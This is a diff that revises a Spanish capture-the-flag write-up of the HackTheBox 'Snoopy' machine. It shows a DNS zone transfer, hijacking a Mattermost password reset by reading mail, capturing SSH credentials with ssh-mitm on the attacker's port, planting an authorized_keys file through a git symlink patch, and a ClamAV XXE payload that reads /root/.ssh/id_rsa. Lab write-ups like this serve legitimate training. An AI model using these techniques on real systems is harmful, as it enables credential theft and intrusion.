@@ -49,15 +49,16 @@ dig axfr snoopy.htb @<IP_SNOOPY>
 ```
 
 ```text
-snoopy.htb.             86400 IN SOA   ns1.snoopy.htb. ns2.snoopy.htb. ...
+snoopy.htb.             86400 IN SOA   ns1.snoopy.htb. ns2.snoopy.htb. 2022032612 ...
 snoopy.htb.             86400 IN NS    ns1.snoopy.htb.
 snoopy.htb.             86400 IN NS    ns2.snoopy.htb.
-mattermost.snoopy.htb.  86400 IN A     172.18.0.x
+mattermost.snoopy.htb.  86400 IN A     172.18.0.3
 mm.snoopy.htb.          86400 IN A     127.0.0.1
-postgres.snoopy.htb.    86400 IN A     172.18.0.x
-provisions.snoopy.htb.  86400 IN A     172.18.0.x
+ns1.snoopy.htb.         86400 IN A     10.0.50.10
+ns2.snoopy.htb.         86400 IN A     10.0.51.10
+postgres.snoopy.htb.    86400 IN A     172.18.0.2
+provisions.snoopy.htb.  86400 IN A     172.18.0.4
 www.snoopy.htb.         86400 IN A     127.0.0.1
-...
 ```
 
 Las IP `172.18.0.x` son contenedores de Docker internos, pero `mm.snoopy.htb` responde a través del nginx del host: es un **Mattermost**. Lo añadimos a `/etc/hosts` junto a los demás.
@@ -153,11 +154,11 @@ En `http://mm.snoopy.htb` pedimos restablecer la contraseña de `sbrown@snoopy.h
 sudo cat /var/mail/sbrown
 ```
 
-El correo viene en **quoted-printable**: los `=` aparecen como `=3D` y las líneas largas se cortan con un `=` al final. Hay que deshacer eso para reconstruir el enlace (algo así):
+Llega un correo de `no-reply@snoopy.htb` con asunto `[Mattermost] Reset your password` y `Content-Transfer-Encoding: quoted-printable`: los `=` aparecen como `=3D` y las líneas largas se cortan con un `=` al final. El enlace sale partido así:
 
 ```text
-http://mm.snoopy.htb/reset_password_complete?token=3Dabcd...=
-efgh...
+http://mm.snoopy.htb/reset_password_complete?token=3D<TOKEN_PARTE_1>=
+<TOKEN_PARTE_2>
 ```
 
 Quitamos el `=` de fin de línea, unimos los trozos y cambiamos `=3D` por `=`. Con el enlace limpio ponemos una contraseña nueva (`<PASS_SBROWN_NUEVA>`) y entramos en Mattermost como `sbrown`.
@@ -184,11 +185,16 @@ ssh-mitm server --listen-port 2222 --remote-host <IP_SNOOPY>
 Enviamos `/server_provision` con `Linux - TCP/2222` y `<IP_ATACANTE>`. Al poco:
 
 ```text
-INFO     Remote authentication succeeded
-         Remote Address: <IP_SNOOPY>:22
-         Username: cbrown
-         Password: <PASS_CBROWN>
+... client version: ssh-2.0-paramiko_3.1.0 (desde <IP_SNOOPY>)
+Remote authentication succeeded
+    Remote Address: <IP_SNOOPY>:22
+    Username: cbrown
+    Password: <PASS_CBROWN>
+got remote command: ls -la
+... session closed
 ```
+
+El cliente es un script con **paramiko** que entra, ejecuta `ls -la` y se va. No necesitamos más: ya tenemos la contraseña.
 
 ```bash
 ssh cbrown@<IP_SNOOPY>
@@ -228,11 +234,21 @@ index 0000000..039727e
 --- /dev/null
 +++ b/renamed-symlink/authorized_keys
 @@ -0,0 +1,1 @@
-+ssh-ed25519 AAAA... (contenido de k.pub)
++<CLAVE_PUBLICA>
 ```
+
+(`<CLAVE_PUBLICA>` es el contenido de `k.pub`.)
 
 ```bash
 sudo -u sbrown /usr/bin/git apply -v p.patch
+```
+
+```text
+Applied patch symlink => renamed-symlink cleanly.
+Applied patch renamed-symlink/authorized_keys cleanly.
+```
+
+```bash
 ssh -i k sbrown@localhost
 ```
 
@@ -248,7 +264,7 @@ sbrown@snoopy:~$ sudo -l
 User sbrown may run the following commands on snoopy:
     (root) NOPASSWD: /usr/local/bin/clamscan ^--debug /home/sbrown/scanfiles/[a-zA-Z0-9.]+$
 sbrown@snoopy:~$ clamscan --version
-ClamAV 1.0.0/...
+ClamAV 1.0.0/26853/...
 ```
 
 ClamAV 1.0.0 tiene **CVE-2023-20052**: el parser de imágenes DMG de macOS lee el *plist* XML del final del archivo con las entidades externas activadas. Un DMG con un `<!ENTITY xxe SYSTEM "/root/.ssh/id_rsa">` hace que `clamscan`, que corre como root, lea ese archivo. Y con `--debug` el contenido del plist acaba impreso en la salida.
